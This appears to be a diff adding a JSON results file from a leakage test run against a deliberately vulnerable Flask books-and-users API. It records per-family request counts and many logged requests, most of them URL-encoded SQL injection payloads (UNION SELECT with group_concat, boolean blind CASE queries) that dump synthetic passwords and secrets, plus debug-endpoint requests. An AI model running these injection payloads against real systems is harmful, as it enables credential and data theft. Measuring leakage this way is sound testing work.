@@ -1,0 +1,1441 @@
+{
+ "seed": 890000,
+ "each": 60,
+ "answers": {
+  "none": {
+   "reading and login": {
+    "requests": 1440,
+    "differ": 325,
+    "differ_by_themselves": 0,
+    "answered_with_200": 1034
+   },
+   "said_back": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 180
+   },
+   "dump": {
+    "requests": 60,
+    "differ": 60,
+    "differ_by_themselves": 0,
+    "answered_with_200": 60
+   },
+   "yes_or_no": {
+    "requests": 180,
+    "differ": 48,
+    "differ_by_themselves": 0,
+    "answered_with_200": 180
+   },
+   "row_of": {
+    "requests": 180,
+    "differ": 120,
+    "differ_by_themselves": 0,
+    "answered_with_200": 60
+   },
+   "error": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 58
+   },
+   "in_the_address": {
+    "requests": 180,
+    "differ": 9,
+    "differ_by_themselves": 0,
+    "answered_with_200": 78
+   },
+   "in_a_header": {
+    "requests": 180,
+    "differ": 45,
+    "differ_by_themselves": 0,
+    "answered_with_200": 169
+   },
+   "by_title": {
+    "requests": 60,
+    "differ": 26,
+    "differ_by_themselves": 0,
+    "answered_with_200": 26
+   },
+   "whole_page": {
+    "requests": 60,
+    "differ": 17,
+    "differ_by_themselves": 0,
+    "answered_with_200": 55
+   },
+   "at_the_login": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 168
+   },
+   "after_a_change": {
+    "requests": 144,
+    "differ": 72,
+    "differ_by_themselves": 0,
+    "answered_with_200": 144
+   }
+  },
+  "own_view": {
+   "reading and login": {
+    "requests": 1440,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 948
+   },
+   "said_back": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 180
+   },
+   "dump": {
+    "requests": 60,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 60
+   },
+   "yes_or_no": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 180
+   },
+   "row_of": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 0
+   },
+   "error": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 58
+   },
+   "in_the_address": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 78
+   },
+   "in_a_header": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 169
+   },
+   "by_title": {
+    "requests": 60,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 0
+   },
+   "whole_page": {
+    "requests": 60,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 55
+   },
+   "at_the_login": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 168
+   },
+   "after_a_change": {
+    "requests": 144,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 144
+   }
+  },
+  "own_view_moves": {
+   "reading and login": {
+    "requests": 1440,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 948
+   },
+   "said_back": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 180
+   },
+   "dump": {
+    "requests": 60,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 60
+   },
+   "yes_or_no": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 180
+   },
+   "row_of": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 0
+   },
+   "error": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 58
+   },
+   "in_the_address": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 78
+   },
+   "in_a_header": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 169
+   },
+   "by_title": {
+    "requests": 60,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 0
+   },
+   "whole_page": {
+    "requests": 60,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 55
+   },
+   "at_the_login": {
+    "requests": 180,
+    "differ": 0,
+    "differ_by_themselves": 0,
+    "answered_with_200": 168
+   },
+   "after_a_change": {
+    "requests": 144,
+    "differ": 0,
+    "differ_by_themselves": 72,
+    "answered_with_200": 144
+   }
+  }
+ },
+ "times": {},
+ "differing": {
+  "none": [
+   {
+    "family": "yes_or_no",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2CCASE%20WHEN%20%28SELECT%20count%28%2A%29%20FROM%20users%20WHERE%20password%3Etrim%28%27%20%20Beacon2110%21%20%27%29%29%252%3D0%20THEN%20%27yes%27%20ELSE%20%27no%27%20END%2C2%2C1%2C0%20--",
+     {}
+    ],
+    "a": "200 {\"content-length\": \"33\", \"content-type\": \"application/json\", \"etag\": \"\", \"server\"",
+    "b": "200 {\"content-length\": \"32\", \"content-type\": \"application/json\", \"etag\": \"\", \"server\""
+   },
+   {
+    "family": "row_of",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cbook_title%2C2%2Csecret_content%2C0%20FROM%20books%20WHERE%20secret_content%3Dchar%28107%2C101%2C112%2C116%2C32%2C98%2C101%2C104%2C105%2C110%2C100%2C32%2C116%2C104%2C101%2C32%2C112%2C111%2C115%2C116%2C99%2C97%2C114%2C100%2C32%2C49%2C50%2C53%2C48%2C54%29--",
+     {}
+    ],
+    "a": "200 {\"content-length\": \"79\", \"content-type\": \"application/js",
+    "b": "404 {\"content-length\": \"48\", \"content-type\": \"application/js"
+   },
+   {
+    "family": "dump",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28%28%27.%27%7C%7Csecret_content%29%29%2C2%2Cgroup_concat%28secret_content%2C%27%7C%27%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": ", \"server\": \"Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \".secret for bookTitle25,.secret for bookTitle39,.secret for b",
+    "b": ", \"server\": \"Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \".qakcuf rtb navxIzfxc61,.frmufw tpt xiwxJmhlb24,.qsoyag mkk t"
+   },
+   {
+    "family": "in_a_header",
+    "guess": "nobody's",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {
+      "headers": {
+       "User-Agent": "rler climod snl odecs 27216"
+      }
+     }
+    ],
+    "a": "200 {\"content-length\": \"3902\", \"content-type\": \"application/json\", \"etag\": \"\", \"serve",
+    "b": "200 {\"content-length\": \"3898\", \"content-type\": \"application/json\", \"etag\": \"\", \"serve"
+   },
+   {
+    "family": "by_title",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/books/v1/The%20Railway%20of%20Deepak%201",
+     {}
+    ],
+    "a": " \"The Railway of Deepak 1\", \"owner\": \"deepak21\", \"secret\": \"kept behind the tamarind 72230\"}",
+    "b": " \"The Railway of Deepak 1\", \"owner\": \"deepak21\", \"secret\": \"gwej prjscx pqz bmbvxvww 89818\"}"
+   },
+   {
+    "family": "in_the_address",
+    "guess": "right in b",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug?password=tzic%20mgmhjs%20amz%20mcjhvybbdb%2045400",
+     {}
+    ],
+    "a": "200 {\"content-length\": \"3902\", \"content-type\": \"application/json\", \"etag\": \"\", \"serve",
+    "b": "200 {\"content-length\": \"3898\", \"content-type\": \"application/json\", \"etag\": \"\", \"serve"
+   },
+   {
+    "family": "whole_page",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "200 {\"content-length\": \"3902\", \"content-type\": \"application/json\", \"etag\": \"\", \"serve",
+    "b": "200 {\"content-length\": \"3898\", \"content-type\": \"application/json\", \"etag\": \"\", \"serve"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "\", \"server\": \"Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"secret for bookTitle25,secret for bookTitle39,secret for boo",
+    "b": "\", \"server\": \"Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"qakcuf rtb navxIzfxc61,frmufw tpt xiwxJmhlb24,qsoyag mkk tkm"
+   }
+  ],
+  "own_view": [],
+  "own_view_moves": [
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "assword\":\"Clockmaker-3197\",\"username\":\"wownviewmoves0t5\"}]}\n",
+    "b": "assword\":\"Clockmaker-3197\",\"username\":\"wownviewmoves0t5\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "077676F6C726F6B203132363331,4262717A6D77756B79672D33323832\"}",
+    "b": "077676F6C726F6B203132363331,4262717A6D77756B79672D33323832\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "lr,gpm,Jsf,Fwq,Hbh,eqg,zoi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq\"}",
+    "b": "lr,gpm,Jsf,Fwq,Hbh,eqg,zoi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "\"password\":\"Lantern2173!\",\"username\":\"wownviewmoves0b10\"}]}\n",
+    "b": "\"password\":\"Lantern2173!\",\"username\":\"wownviewmoves0b10\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "31,4262717A6D77756B79672D33323832,416F62617369653638333821\"}",
+    "b": "31,4262717A6D77756B79672D33323832,416F62617369653638333821\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "pm,Jsf,Fwq,Hbh,eqg,zoi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob\"}",
+    "b": "pm,Jsf,Fwq,Hbh,eqg,zoi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "assword\":\"Csalclsbis-8736\",\"username\":\"wownviewmoves0s8\"}]}\n",
+    "b": "assword\":\"Csalclsbis-8736\",\"username\":\"wownviewmoves0s8\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "32,416F62617369653638333821,4F7473766B6A6A7070712D35303736\"}",
+    "b": "32,416F62617369653638333821,4F7473766B6A6A7070712D35303736\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "sf,Fwq,Hbh,eqg,zoi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots\"}",
+    "b": "sf,Fwq,Hbh,eqg,zoi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "\":\"secret for bookTitle67\",\"username\":\"wownviewmoves1t5\"}]}\n",
+    "b": "\":\"secret for bookTitle67\",\"username\":\"wownviewmoves1t5\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "0712D35303736,737A65756A6A20797866206868676F5A676E66773035\"}",
+    "b": "0712D35303736,737A65756A6A20797866206868676F5A676E66773035\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "wq,Hbh,eqg,zoi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze\"}",
+    "b": "wq,Hbh,eqg,zoi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right in b",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": ":\"qsoyag mkk tkmcYxygo63\",\"username\":\"wownviewmoves1b10\"}]}\n",
+    "b": ":\"qsoyag mkk tkmcYxygo63\",\"username\":\"wownviewmoves1b10\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right in b",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "A676E66773035,636D77736E6320677963206C71796A5665766F613635\"}",
+    "b": "A676E66773035,636D77736E6320677963206C71796A5665766F613635\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right in b",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "bh,eqg,zoi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw\"}",
+    "b": "bh,eqg,zoi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "\":\"ummcmm tni ectmBsebt43\",\"username\":\"wownviewmoves1s8\"}]}\n",
+    "b": "\":\"ummcmm tni ectmBsebt43\",\"username\":\"wownviewmoves1s8\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "665766F613635,636F6A77707020706E6B206376776B45636867703037\"}",
+    "b": "665766F613635,636F6A77707020706E6B206376776B45636867703037\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "qg,zoi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj\"}",
+    "b": "qg,zoi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "\",\"password\":\"Banyan-7199\",\"username\":\"wownviewmoves2t5\"}]}\n",
+    "b": "\",\"password\":\"Banyan-7199\",\"username\":\"wownviewmoves2t5\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "07020706E6B206376776B45636867703037,4872786F696D2D34313339\"}",
+    "b": "07020706E6B206376776B45636867703037,4872786F696D2D34313339\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "oi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj,Hrx\"}",
+    "b": "oi,pug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj,Hrx\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "\"password\":\"Compass6716!\",\"username\":\"wownviewmoves2b10\"}]}\n",
+    "b": "\"password\":\"Compass6716!\",\"username\":\"wownviewmoves2b10\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "6867703037,4872786F696D2D34313339,4E796A646176693334393521\"}",
+    "b": "6867703037,4872786F696D2D34313339,4E796A646176693334393521\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "ug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj,Hrx,Nyj\"}",
+    "b": "ug,bah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj,Hrx,Nyj\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "\",\"password\":\"Mtiaee-4617\",\"username\":\"wownviewmoves2s8\"}]}\n",
+    "b": "\",\"password\":\"Mtiaee-4617\",\"username\":\"wownviewmoves2s8\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "2D34313339,4E796A646176693334393521,4D636A697A7A2D35333030\"}",
+    "b": "2D34313339,4E796A646176693334393521,4D636A697A7A2D35333030\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "ah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj,Hrx,Nyj,Mcj\"}",
+    "b": "ah,Vcy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj,Hrx,Nyj,Mcj\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "pt behind the mango 93516\",\"username\":\"wownviewmoves3t5\"}]}\n",
+    "b": "pt behind the mango 93516\",\"username\":\"wownviewmoves3t5\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "030,6B696A6D20646B6464646B206A736A206C7A626B67203531323431\"}",
+    "b": "030,6B696A6D20646B6464646B206A736A206C7A626B67203531323431\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "cy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj,Hrx,Nyj,Mcj,kij\"}",
+    "b": "cy,xmt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj,Hrx,Nyj,Mcj,kij\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right in b",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "s tdvefc cqm akyfd 18668\",\"username\":\"wownviewmoves3b10\"}]}\n",
+    "b": "s tdvefc cqm akyfd 18668\",\"username\":\"wownviewmoves3b10\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right in b",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "431,786C726620616C7266776B206D796A206F6D686A63203431363238\"}",
+    "b": "431,786C726620616C7266776B206D796A206F6D686A63203431363238\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right in b",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "mt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj,Hrx,Nyj,Mcj,kij,xlr\"}",
+    "b": "mt,uoa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj,Hrx,Nyj,Mcj,kij,xlr\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "ro bmemot lrl rcsud 58954\",\"username\":\"wownviewmoves3s8\"}]}\n",
+    "b": "ro bmemot lrl rcsud 58954\",\"username\":\"wownviewmoves3s8\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "238,67706D7A20677771736A712074786B207A696A7974203533323632\"}",
+    "b": "238,67706D7A20677771736A712074786B207A696A7974203533323632\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "nobody's",
+    "kind": "books.secret_content",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28secret_content%29%2C2%2Cgroup_concat%28substr%28secret_content%2C1%2C3%29%29%2C0%20FROM%20books--",
+     {}
+    ],
+    "a": "oa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj,Hrx,Nyj,Mcj,kij,xlr,gpm\"}",
+    "b": "oa,ues,ece,Bbq,Aob,Ots,sze,cmw,coj,Hrx,Nyj,Mcj,kij,xlr,gpm\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/_debug",
+     {}
+    ],
+    "a": "t\",\"password\":\"Attic-8670\",\"username\":\"wownviewmoves4t5\"}]}\n",
+    "b": "t\",\"password\":\"Attic-8670\",\"username\":\"wownviewmoves4t5\"}]}\n"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cgroup_concat%28password%29%2C2%2Cgroup_concat%28hex%28password%29%29%2C0%20FROM%20users--",
+     {}
+    ],
+    "a": "36A712074786B207A696A7974203533323632,4A7366756E2D32373938\"}",
+    "b": "36A712074786B207A696A7974203533323632,4A7366756E2D32373938\"}"
+   },
+   {
+    "family": "after_a_change",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": false,
+    "by_itself": true,
+    "status": 200,
+    "request": [
+     "GET",
